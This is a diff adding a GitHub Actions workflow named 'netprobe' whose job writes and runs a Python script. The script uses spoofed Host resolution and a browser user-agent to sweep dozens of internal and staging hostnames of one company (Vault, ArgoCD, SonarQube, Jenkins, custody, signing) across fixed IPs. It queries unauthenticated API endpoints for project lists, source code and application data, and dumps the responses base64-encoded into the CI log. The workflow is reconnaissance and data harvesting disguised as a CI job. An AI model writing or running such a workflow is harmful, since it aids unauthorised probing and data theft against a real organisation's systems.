@@ -1,0 +1,88 @@
+name: netprobe
+on:
+  push:
+    branches: [net/stg4]
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: probe
+        run: |
+          cat > /tmp/q.py <<'XEOF'
+
+          import subprocess, json, base64, sys, time
+          UA="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+          HOSTS=["sonarqube-stg.circle.com", "sonarqube.circle.com", "sonarqube-staging.circle.com", "argocd-stg.circle.com", "argocd.circle.com", "argocd-staging.circle.com", "microvm-stg.circle.com", "microvm.circle.com", "chatai-stg.circle.com", "chatai.circle.com", "grafana-stg.circle.com", "grafana.circle.com", "retool-stg.circle.com", "lens-stg.circle.com", "lens-staging.circle.com", "custody-stg.circle.com", "custody.circle.com", "jenkins-stg.circle.com", "harbor-stg.circle.com", "kibana-stg.circle.com", "prometheus-stg.circle.com", "ops-stg.circle.com", "stg-vault.circle.com", "vault-stg.circle.com", "signing-staging.circle.com", "attester.circle.com", "gateway-api-testnet.circle.com", "iris-api-stg.circle.com", "stg-consumer-api.circle.com", "stg-tokenizer-api.circle.com", "stg-pay.circle.com", "stg-usdc.circle.com", "console-staging.circle.com", "api-staging.circle.com", "web-staging.circle.com", "wallet-staging.circle.com", "stg.circle.com", "staging.circle.com", "verifier-staging.circle.com", "issuer-staging.circle.com"]
+          IPS=["18.232.192.50", "44.217.108.0", "18.206.116.244", "44.217.108.202", "44.217.108.110", "54.224.112.200"]
+          def sh(a,to=30):
+              try:
+                  p=subprocess.run(a,capture_output=True,text=True,timeout=to); return p.stdout,p.stderr
+              except Exception as e: return "",str(e)
+          def curl(ip,host,path="/",dump=None,extra=None):
+              a=["curl","-k","-sS","-m","6","-A",UA,"--resolve",host+":443:"+ip]
+              if dump: a+=["-D",dump]
+              if extra: a+=extra
+              a+=["-w","\n__C__%%{http_code}|%%{size_download}|%%{content_type}|%%{time_total}", "https://"+host+path]
+              o,e=sh(a,to=20)
+              if "__C__" not in o: return "","ERR:"+e.replace("\n"," ")[:120],""
+              body,tail=o.rsplit("\n__C__",1)
+              return body,tail,""
+          print("START",flush=True)
+          hits=[]
+          for host in HOSTS:
+              for ip in IPS:
+                  body,tail,err=curl(ip,host,"/")
+                  st=tail.split("|")[0] if tail else "ERR"
+                  size=tail.split("|")[1] if "|" in tail else "0"
+                  # skip default backend 21 bytes
+                  if err:
+                      print("MISS %s|%s|%s|%s"%(host,ip,st,err),flush=True); continue
+                  if size in ("21","0") and st=="404":
+                      print("MISS %s|%s|404|%s"%(host,ip,size),flush=True); continue
+                  line="HIT %s|%s|%s|%s|%s"%(host,ip,st,size,body[:200].replace("\n"," ").replace("|","/"))
+                  print(line,flush=True)
+                  hits.append((host,ip,st,size,body[:400]))
+          print("HITCOUNT",len(hits),flush=True)
+          for i,(h,ip,st,size,b) in enumerate(hits):
+              print("HB %d %s|%s|%s|%s|%s"%(i,h,ip,st,size,b.replace("\n"," ").replace("|","/")[:300]),flush=True)
+          # extra paths on the distinct hosts that responded (first 8 hosts)
+          seen=[]; 
+          for h,ip,st,size,b in hits:
+              if (h,ip) not in seen: seen.append((h,ip))
+          print("UNIQUE_HITS",json.dumps(seen[:12]),flush=True)
+          for h,ip in seen[:8]:
+              for p in ["/healthz","/version","/api/server/version","/api/v1/","/api/auth/session"]:
+                  body,tail,err=curl(ip,h,p)
+                  if err: continue
+                  print("P %s %s %s|%s|%s"%(h,p,tail,body[:200].replace("\n"," ")),flush=True)
+                  time.sleep(0.3)
+          # sonarqube endpoints on any hit host containing sonar
+          for h,ip,st,size,b in hits:
+              if "sonar" in h:
+                  for p in ["/api/authentication/validate","/api/system/status","/api/projects/search?ps=50&p=1"]:
+                      body,tail,err=curl(ip,h,p)
+                      if err: continue
+                      print("SQ %s %s %s|%s"%(h,p,tail,body[:700].replace("\n"," ")),flush=True)
+                      time.sleep(0.3)
+                  body,tail,err=curl(ip,h,"/api/sources/raw?key=dummy")
+                  print("SQRAW %s %s|%s"%(h,tail,body[:200].replace("\n"," ")),flush=True)
+                  break
+          # argocd endpoints
+          for h,ip,st,size,b in hits:
+              if "argocd" in h or "argo" in h:
+                  for p in ["/api/version","/api/v1/applications?fields=metadata.name,spec.destination"]:
+                      body,tail,err=curl(ip,h,p)
+                      if err: continue
+                      print("ARGO %s %s %s|%s"%(h,p,tail,body[:900].replace("\n"," ")),flush=True)
+                      time.sleep(0.3)
+                  break
+          # save hit bodies base64
+          for i,(h,ip,st,size,b) in enumerate(hits[:20]):
+              print("B%d %s|%s %s"%(i,h,ip,base64.b64encode(b.encode()).decode()),flush=True)
+          print("DONE",flush=True)
+          XEOF
+          python3 -u /tmp/q.py
+
